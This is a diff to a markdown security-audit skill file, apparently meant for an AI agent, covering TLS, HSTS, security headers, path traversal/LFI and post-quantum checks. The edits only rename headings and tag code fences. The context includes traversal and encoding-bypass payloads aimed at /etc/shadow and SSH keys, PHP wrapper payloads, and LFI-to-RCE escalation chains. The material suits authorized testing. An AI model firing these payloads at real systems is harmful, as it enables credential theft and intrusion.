@@ -23,7 +23,7 @@ Skill for auditing cryptographic configuration, transport-layer protection, secu
 
 **Reference:** `references/tls_weak_configuration.md` (CWE-326, MEDIUM)
 
-### Detection
+### TLS Detection
 
 ```bash
 # Protocol version enumeration
@@ -78,7 +78,7 @@ openssl s_client -connect TARGET:443 -servername internal.corp.local
 - Weak TLS on internal services + SSRF = intercept internal traffic
 - Invalid cert + DNS spoofing = convincing phishing site
 
-### Key CVEs
+### TLS Key CVEs
 
 - CVE-2014-0160 (Heartbleed) - memory disclosure via TLS heartbeat
 - CVE-2014-3566 (POODLE) - SSLv3 CBC padding oracle
@@ -92,7 +92,7 @@ openssl s_client -connect TARGET:443 -servername internal.corp.local
 
 **Reference:** `references/hsts_missing.md` (CWE-319, LOW)
 
-### Detection
+### HSTS Detection
 
 ```bash
 # Check HSTS header
@@ -110,7 +110,7 @@ curl -sI https://TARGET/login | grep -i set-cookie
 
 ### Weak Configurations to Report
 
-```
+```bash
 Strict-Transport-Security: max-age=0                              # disabled
 Strict-Transport-Security: max-age=300                            # too short
 Strict-Transport-Security: max-age=31536000                       # missing includeSubDomains
@@ -119,14 +119,14 @@ Header present on HTTPS but HTTP does not redirect
 Session cookie without Secure flag
 ```
 
-### Escalation Chain
+### HSTS Escalation Chain
 
 1. No HSTS + no HTTP redirect = first request interceptable
 2. Cookie without Secure flag = cookie sent over HTTP
 3. MitM on hostile network (public WiFi, ARP spoof) = session hijack
 4. Missing `includeSubDomains` = subdomain can set cookies for parent domain
 
-### Key CVEs
+### HSTS Key CVEs
 
 - CVE-2023-46218 (curl) - mixed-case domain bypasses HSTS matching
 - CVE-2022-30115 (curl) - HSTS bypass via STARTTLS in non-HTTP protocols
@@ -138,7 +138,7 @@ Session cookie without Secure flag
 
 **Reference:** `references/security_headers_missing.md` (CWE-693, MEDIUM)
 
-### Detection
+### Headers Detection
 
 ```bash
 curl -sI https://TARGET/ | grep -iE \
@@ -160,7 +160,7 @@ curl -sI https://TARGET/ | grep -iE \
 
 Flag these CSP directives as weak:
 
-```
+```text
 script-src * 'unsafe-inline' 'unsafe-eval'        # effectively no CSP
 script-src 'self' https: data: blob:               # too broad
 script-src 'self' *.googleapis.com *.cloudflare.com # JSONP gadgets
@@ -187,7 +187,7 @@ If authenticated page loads in iframe without `X-Frame-Options` or `frame-ancest
 
 Upload a file with HTML content but `Content-Type: image/png`. If browser renders it as HTML without `X-Content-Type-Options: nosniff`, the finding is confirmed.
 
-### Key CVEs
+### Headers Key CVEs
 
 - CVE-2023-29489 (cPanel) - XSS with no CSP in proxy error pages
 - CVE-2020-6519 (Chrome) - CSP bypass via bookmarklets
@@ -205,7 +205,7 @@ Watch for: `file`, `path`, `page`, `template`, `lang`, `locale`, `include`, `vie
 
 ### Basic Payloads
 
-```
+```text
 ../../../../etc/passwd
 ../../../../etc/shadow
 ../../../../proc/self/environ
@@ -216,7 +216,7 @@ Watch for: `file`, `path`, `page`, `template`, `lang`, `locale`, `include`, `vie
 
 ### Encoding Bypasses
 
-```
+```text
 # Standard URL encoding
 ..%2f..%2f..%2f..%2fetc%2fpasswd
 
@@ -245,7 +245,7 @@ Watch for: `file`, `path`, `page`, `template`, `lang`, `locale`, `include`, `vie
 
 ### PHP Wrappers (when PHP backend detected)
 
-```
+```text
 php://filter/convert.base64-encode/resource=index.php
 php://filter/read=convert.base64-encode/resource=../config.php
 php://input                                   # POST body as include
@@ -265,14 +265,14 @@ Also try: `/var/log/nginx/access.log`, `/proc/self/fd/2`
 
 ### Windows Targets
 
-```
+```text
 ..\..\..\..\windows\win.ini
 ..%5c..%5c..%5cwindows%5cwin.ini
 C:\inetpub\wwwroot\web.config
 C:\Users\Administrator\.ssh\id_rsa
 ```
 
-### Escalation Chain
+### LFI Escalation Chain
 
 1. Path traversal -> read `.env` / `config.php` -> database credentials
 2. LFI + log poisoning -> RCE
@@ -280,7 +280,7 @@ C:\Users\Administrator\.ssh\id_rsa
 4. LFI + file upload -> upload `.jpg` with PHP code, include via LFI -> RCE
 5. Read SSH keys -> direct server login
 
-### Key CVEs
+### LFI Key CVEs
 
 - CVE-2021-41773 (Apache 2.4.49) - path normalization bypass with `%2e`
 - CVE-2021-42013 (Apache 2.4.50) - double-encoding bypass of above fix (`%%32%65`)
@@ -294,7 +294,7 @@ C:\Users\Administrator\.ssh\id_rsa
 
 **Reference:** `references/post_quantum_readiness.md` (CWE-311, LOW)
 
-### Detection
+### PQC Detection
 
 ```bash
 # Check hybrid PQC group support
